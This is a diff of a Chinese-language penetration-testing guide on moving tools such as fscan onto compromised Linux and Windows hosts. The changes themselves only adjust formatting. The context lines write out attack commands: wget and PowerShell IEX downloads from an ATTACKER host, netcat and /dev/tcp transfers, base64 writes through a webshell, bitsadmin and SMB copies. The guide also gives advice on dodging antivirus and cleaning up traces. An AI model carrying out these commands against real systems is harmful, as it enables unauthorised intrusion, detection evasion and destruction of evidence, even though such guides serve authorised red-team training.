@@ -25,6 +25,7 @@ ls /pentest/arsenal/fscan/
 ```
 
 投递前根据目标平台选择正确的二进制：
+
 ```bash
 # 确认目标架构
 uname -m   # Linux: x86_64 → amd64, aarch64 → arm64
@@ -39,7 +40,7 @@ python3 -m http.server 8888 --directory /pentest/arsenal/fscan/
 在本地通过代理隧道执行工具 vs 把工具传到目标上直接执行，这不是随意选择：
 
 | 因素 | 本地通过隧道执行 | 目标上直接执行 |
-| ------|------------------|----------------|
+| ------ | ------------------ | ---------------- |
 | 网络流量 | 所有扫描流量走隧道，带宽受限 | 流量从目标直接发出，无瓶颈 |
 | ICMP | SOCKS5 不支持 ICMP，存活探测失效 | 正常发 ICMP 包，存活探测正常 |
 | UDP | SOCKS5 通常不支持 UDP | 正常 UDP 通信 |
@@ -76,6 +77,7 @@ Linux 下 AV 检测风险通常很低（大多数 Linux 服务器没有 EDR）�
 ### 方法 1：wget / curl（首选，最常用）
 
 攻击机开 HTTP 服务：
+
 ```bash
 # 攻击机：在工具目录开 HTTP
 cd /path/to/tools
@@ -85,6 +87,7 @@ python3 -m http.server 8888 --bind 0.0.0.0
 ```
 
 目标机下载：
+
 ```bash
 # wget（最常见，几乎所有 Linux 发行版都有）
 wget http://ATTACKER:8888/fscan -O /tmp/fscan && chmod +x /tmp/fscan
@@ -106,6 +109,7 @@ python2 -c "import urllib; urllib.urlretrieve('http://ATTACKER:8888/fscan', '/tm
 ### 方法 3：nc（Netcat）传输
 
 不需要 HTTP 服务，适合极简环境：
+
 ```bash
 # 攻击机（发送端）
 nc -lvp 4444 < fscan
@@ -116,6 +120,7 @@ chmod +x /tmp/fscan
 ```
 
 反向模式（目标不能连攻击机，但攻击机能连目标）：
+
 ```bash
 # 目标机（监听）
 nc -lvp 4444 > /tmp/fscan
@@ -127,6 +132,7 @@ nc TARGET 4444 < fscan
 ### 方法 4：/dev/tcp（Bash 内建，无需任何外部工具）
 
 当目标极简环境（busybox、docker 容器等）没有 wget/curl/nc 时：
+
 ```bash
 # 攻击机开 nc 监听
 nc -lvp 4444 < fscan
@@ -139,6 +145,7 @@ chmod +x /tmp/fscan
 ### 方法 5：base64 编码传输（通过 RCE/webshell 写入）
 
 当目标完全不出网、只能通过漏洞执行命令时的终极方案：
+
 ```bash
 # 攻击机：编码
 base64 -w0 fscan > fscan.b64
@@ -197,6 +204,7 @@ IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER:8888/script.ps1')
 ```cmd
 bitsadmin /transfer job /download /priority high http://ATTACKER:8888/tool.exe C:\Windows\Temp\tool.exe
 ```
+
 BITS 是 Windows Update 用的后台传输服务，比 certutil 更隐蔽。
 
 ### 方法 4：SMB 共享（内网传输首选）
@@ -211,6 +219,7 @@ BITS 是 Windows Update 用的后台传输服务，比 certutil 更隐蔽。
 :: 或者拷贝过来
 copy \\ATTACKER\share\tool.exe C:\Windows\Temp\tool.exe
 ```
+
 SMB 在内网环境中非常自然，不容易触发告警。
 
 ### 方法 5：base64 + PowerShell
@@ -264,6 +273,7 @@ Windows 下 AV 检测更严格，需要更多技巧：
 ## 痕迹清理
 
 工具执行完后要清理：
+
 ```bash
 # Linux
 rm -f /tmp/fscan /tmp/result.txt
